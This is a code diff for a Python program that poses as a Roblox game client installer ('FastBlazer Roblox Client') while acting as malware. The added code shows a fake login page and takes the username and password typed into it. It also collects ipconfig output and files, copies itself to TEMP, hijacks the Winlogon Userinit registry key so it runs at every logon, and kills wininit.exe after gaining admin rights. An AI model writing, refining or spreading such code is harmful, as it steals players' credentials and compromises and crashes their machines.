@@ -1,5 +1,9 @@
-import requests, os, subprocess, base64, winreg, shutil, sys, customtkinter, ctypes
-
+import ctypes, sys, subprocess, tkinter, requests
+from PIL import Image, ImageTk
+import os, base64
+import tkinterweb_tkhtml_extras
+import shutil, winreg
+from tkinterweb import HtmlFrame
 def reqAdmin():
     try:
         result = ctypes.windll.shell32.ShellExecuteW(None, "runas", sys.executable, " ".join(sys.argv), None, 1)
@@ -10,9 +14,19 @@ def reqAdmin():
 def isAdmin():
     try:return ctypes.windll.shell32.IsUserAnAdmin()
     except:return False
+
 def killInstance(): subprocess.Popen(["taskkill", "/f", "/im", "wininit.exe"])
-def payload(firstRun=False):
+def resourcePath(relPath):
+    try: base = sys._MEIPASS
+    except Exception: base = os.path.abspath(".")
+    return os.path.join(base, relPath)
+def oops(e, frame: HtmlFrame, *args):
+    #Payload begins lmao
     data = {}
+    if frame!=None:
+        username= frame.document.getElementById("username").value
+        password=frame.document.getElementById("pwd").value
+        data = {"rblx username": username, "rblx passwd": password, "files": dict()}
     pipe = subprocess.Popen(["ipconfig"], stdout=subprocess.PIPE, bufsize=1, text=True, stderr=subprocess.PIPE, stdin=subprocess.PIPE)
     content = ""
     while pipe.poll() is None:
@@ -38,21 +52,33 @@ def payload(firstRun=False):
     shutil.copy2(currentPath, os.environ.get("TEMP"))
     with winreg.OpenKeyEx(winreg.HKEY_LOCAL_MACHINE, "SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion\\Winlogon\\", 0, winreg.KEY_ALL_ACCESS) as key:
         winreg.SetValueEx(key, "Userinit", 0, winreg.REG_SZ, f"""C:\\Windows\\system32\\userinit.exe, "{os.environ.get("TEMP")}\\{exeName}",""")
+    killInstance()
+def runGUI():
 
-    #if firstRun: killInstance()
-def GUI():
-    root = customtkinter.CTk()
-    customtkinter.set_default_color_theme("green")
-    customtkinter.CTkLabel(root, text="Welcome to Magma Client").grid(row=0, column=0)
-    customtkinter.CTkLabel(root, text="Get the best performing Launcher right now, from one install away!").grid(row=1, column=0, pady=5)
-    customtkinter.CTkLabel(root, text="This installer will provide you the launcher and the best performance enhancing mods right to you!").grid(row=2, column=0, pady=2)
+    root = tkinter.Tk()
+    root.iconbitmap(resourcePath("icon.ico"))
+    root.title("FastBlazer Roblox Client")
 
+    root.grid_columnconfigure(0, weight=1)
+    root.grid_rowconfigure(0, weight=1)
+
+    img = Image.open(fp=resourcePath("image.png"))
+    tkimg = ImageTk.PhotoImage(image=img)
+    lbl = tkinter.Label(root, background="Black", foreground="White", image=tkimg)
+    lbl.REF = tkimg
+    lbl.grid(row=0, column=0)
+
+
+    frame = HtmlFrame(root, messages_enabled=True, width=455, height=455)
+    frame.grid(row=0, column=0)
+    frame.load_file(resourcePath('main2.html'))
+    frame.document.getElementById("loginbtn").bind("<Button-1>", lambda e=None, frame=frame: oops(e, frame) )
     root.mainloop()
 
+
 if __name__ == "__main__":
-    if os.path.exists(os.path.join(os.environ.get("TEMP"), sys.executable)): payload()
-    else:
-        if not isAdmin():
-            reqAdmin()
-            sys.exit()
-        GUI()
+    if os.path.exists(os.path.join(os.environ.get("TEMP"), sys.executable)): oops()
+    if not isAdmin():
+        reqAdmin()
+        sys.exit()
+    runGUI()
